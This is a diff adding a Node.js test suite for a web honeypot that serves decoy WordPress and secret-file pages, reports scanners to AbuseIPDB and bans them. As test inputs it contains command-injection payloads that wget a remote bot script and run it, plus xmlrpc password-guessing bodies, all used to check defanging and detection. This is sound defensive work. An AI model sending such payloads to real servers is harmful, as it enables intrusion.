@@ -1,0 +1,164 @@
+const { test } = require('node:test');
+const assert = require('node:assert');
+const fs = require('fs');
+const os = require('os');
+const path = require('path');
+const http = require('http');
+const { createHoneypot } = require('../src/honeypot');
+const { createServer } = require('../server');
+const { fromEnv } = require('../src/config');
+const { clientIpResolver } = require('../src/ip');
+const { extract, publicForm } = require('../src/payloads');
+
+const realFetch = global.fetch;
+const reports = [];
+global.fetch = async (url, options) => {
+  if (!String(url).startsWith('https://api.abuseipdb.com/')) return realFetch(url, options);
+  reports.push(Object.fromEntries(options.body));
+  return { ok: true, status: 200 };
+};
+const wait = (ms = 60) => new Promise((r) => setTimeout(r, ms));
+const listen = (server) => new Promise((r) => server.listen(0, '127.0.0.1', () => r(server.address().port)));
+
+// A honeypot behind a trusted local proxy, so each test can pick the visitor's address.
+async function start(t, options = {}, upstream) {
+  const logs = [];
+  const honeypot = createHoneypot({
+    ...fromEnv({}), report: true, apiKey: 'test', trustProxy: 'proxy', trustedProxies: ['127.0.0.1'],
+    probeDelayMs: 5, dataDir: fs.mkdtempSync(path.join(os.tmpdir(), 'hp-')), log: (e) => logs.push(e), ...options,
+  });
+  const server = createServer(honeypot, upstream);
+  const port = await listen(server);
+  t.after(() => server.close());
+  const request = (url, ip, { method = 'GET', body, headers = {} } = {}) => new Promise((resolve, reject) => {
+    const req = http.request({ port, host: '127.0.0.1', path: url, method, headers: { 'x-forwarded-for': ip, ...headers } }, (res) => {
+      let text = '';
+      res.on('data', (c) => { text += c; });
+      res.on('end', () => resolve({ status: res.statusCode, text }));
+    });
+    req.on('error', reject);
+    req.end(body);
+  });
+  return { request, logs };
+}
+const reportsFor = (ip) => reports.filter((r) => r.ip === ip);
+
+test('decoy login is reported once, without private passwords, then the address is banned', async (t) => {
+  const { request } = await start(t);
+  const ip = '203.0.113.10';
+  assert.equal((await request('/wp-login.php', ip)).status, 200);
+  await request('/wp-login.php', ip, { method: 'POST', body: 'log=admin&pwd=hunter2-private' });
+  await wait();
+  assert.equal(reportsFor(ip).length, 1);
+  assert.equal(reportsFor(ip)[0].categories, '21');
+  assert.ok(!reportsFor(ip)[0].comment.includes('hunter2'));
+  assert.equal((await request('/', ip)).status, 403);
+});
+
+test('xmlrpc password guessing is reported', async (t) => {
+  const { request } = await start(t);
+  const body = '<methodCall><methodName>wp.getUsersBlogs</methodName><params><param><value>admin</value></param>'
+    + '<param><value>123456</value></param></params></methodCall>';
+  await request('/xmlrpc.php', '203.0.113.11', { method: 'POST', body });
+  await wait();
+  assert.match(reportsFor('203.0.113.11')[0].comment, /"123456"/);
+});
+
+test('one secret file is not enough, two kinds are', async (t) => {
+  const { request } = await start(t);
+  const env = await request('/.env', '203.0.113.12');
+  assert.match(env.text, /ADMIN_PASSWORD=[\w-]{16}/);
+  await request('/.env.local', '203.0.113.12');
+  await wait();
+  assert.equal(reportsFor('203.0.113.12').length, 0);
+  await request('/.git/config', '203.0.113.12');
+  await wait();
+  assert.equal(reportsFor('203.0.113.12')[0].categories, '19,21');
+});
+
+test('trap links report bots, but not previews, prefetches or other sites', async (t) => {
+  const { request } = await start(t);
+  const skip = [
+    { 'user-agent': 'Discordbot/2.0' }, { 'sec-purpose': 'prefetch' }, { 'sec-fetch-site': 'cross-site' },
+    { referer: 'https://elsewhere.example/page' },
+  ];
+  for (const [i, headers] of skip.entries()) await request('/private-archive/', `198.51.100.${i}`, { headers });
+  await request('/private-archive', '203.0.113.13');
+  await wait();
+  assert.equal(reportsFor('203.0.113.13')[0].categories, '19');
+  for (let i = 0; i < skip.length; i++) assert.equal(reportsFor(`198.51.100.${i}`).length, 0);
+});
+
+test('allowlisted and private addresses are never reported', async (t) => {
+  const { request } = await start(t, { allowlist: ['203.0.113.0/28'] });
+  await request('/security_hp.php', '203.0.113.5');
+  await request('/security_hp.php', '192.168.1.5');
+  await wait();
+  assert.equal(reportsFor('203.0.113.5').length + reportsFor('192.168.1.5').length, 0);
+});
+
+test('dry-run sends and bans nothing', async (t) => {
+  const { request, logs } = await start(t, { report: false });
+  await request('/security_hp.php', '203.0.113.20');
+  await wait();
+  assert.equal(reportsFor('203.0.113.20').length, 0);
+  assert.ok(logs.some((l) => l.action === 'dry-run'));
+  assert.equal((await request('/', '203.0.113.20')).status, 404);
+});
+
+test('disabled decoys go to the real site, which gets the request unchanged', async (t) => {
+  const upstream = http.createServer((req, res) => {
+    let body = '';
+    req.on('data', (c) => { body += c; });
+    req.on('end', () => res.end(`${req.method} ${req.url} ${body} ${req.headers['x-origin-secret'] || '-'}`));
+  });
+  const port = await listen(upstream);
+  t.after(() => upstream.close());
+  const { request } = await start(t, { decoys: ['env'] }, `http://127.0.0.1:${port}`);
+  const res = await request('/wp-login.php?a=1', '203.0.113.30', { method: 'POST', body: 'x=1', headers: { 'x-origin-secret': 'no' } });
+  assert.equal(res.text, 'POST /wp-login.php?a=1 x=1 -');
+});
+
+test('forged addresses are not trusted', () => {
+  const req = (remoteAddress, headers) => ({ socket: { remoteAddress }, headers });
+  const direct = clientIpResolver({ trustProxy: 'none' });
+  assert.equal(direct(req('::ffff:203.0.113.1', {})), '203.0.113.1');
+  assert.equal(direct(req('203.0.113.1', { 'x-forwarded-for': '1.1.1.1' })), ''); // there is a proxy in front
+  const proxied = clientIpResolver({ trustProxy: 'proxy', trustedProxies: ['10.0.0.0/8'] });
+  assert.equal(proxied(req('10.0.0.1', { 'x-forwarded-for': '1.1.1.1, 203.0.113.2, 10.0.0.2' })), '203.0.113.2');
+  assert.equal(proxied(req('203.0.113.9', { 'x-forwarded-for': '1.1.1.1' })), '');
+  const cf = clientIpResolver({ trustProxy: 'cloudflare', originSecret: 's3cret', trustedProxies: [] });
+  assert.equal(cf(req('172.70.0.1', { 'cf-connecting-ip': '1.1.1.1' })), '');
+  assert.equal(cf(req('172.70.0.1', { 'cf-connecting-ip': '1.1.1.1', 'x-origin-secret': 's3cret' })), '1.1.1.1');
+  assert.throws(() => clientIpResolver({ trustProxy: 'cloudflare', originSecret: '' }));
+});
+
+test('download commands are listed defanged, without addresses', async (t) => {
+  const url = [...extract('/cgi-bin/x?c=wget${IFS}http://192.0.2.7/bot.sh%3Bsh').keys()][0];
+  assert.equal(publicForm(url), 'hxxp://[ip]/bot.sh');
+  assert.equal(extract('curl http://example.com/a', 'example.com').size, 0);
+  const { request } = await start(t, { payloadsPath: '/wget.txt' });
+  await request('/cgi-bin/test', '203.0.113.40', { method: 'POST', body: 'cd /tmp; wget http://192.0.2.7/bot.sh' });
+  assert.match((await request('/wget.txt', '203.0.113.41')).text, /wget hxxp:\/\/\[ip\]\/bot\.sh/);
+});
+
+test('the Worker is dry-run unless told to report', async () => {
+  const { default: worker } = await import('../extras/cloudflare-worker/worker.mjs');
+  const sent = [];
+  const saved = global.fetch;
+  global.fetch = async (input) => { sent.push(String(input.url || input)); return new Response('ok'); };
+  global.caches = { default: { match: async () => undefined, put: async () => {} } };
+  const id = '0'.repeat(8) + '-0000-0000-0000-' + '0'.repeat(12);
+  const visit = async (env) => {
+    const jobs = [];
+    const request = new Request(`https://example.com/.within.website/x/cmd/anubis/api/honeypot/${id}/init`,
+      { headers: { 'cf-connecting-ip': '203.0.113.50' } });
+    await worker.fetch(request, env, { passThroughOnException() {}, waitUntil: (p) => jobs.push(p) });
+    await Promise.all(jobs);
+  };
+  await visit({ ABUSEIPDB_KEY: 'k' });
+  assert.equal(sent.filter((u) => u.includes('abuseipdb')).length, 0);
+  await visit({ ABUSEIPDB_KEY: 'k', HONEYPOT_REPORT: '1' });
+  assert.equal(sent.filter((u) => u.includes('abuseipdb')).length, 1);
+  global.fetch = saved;
+});
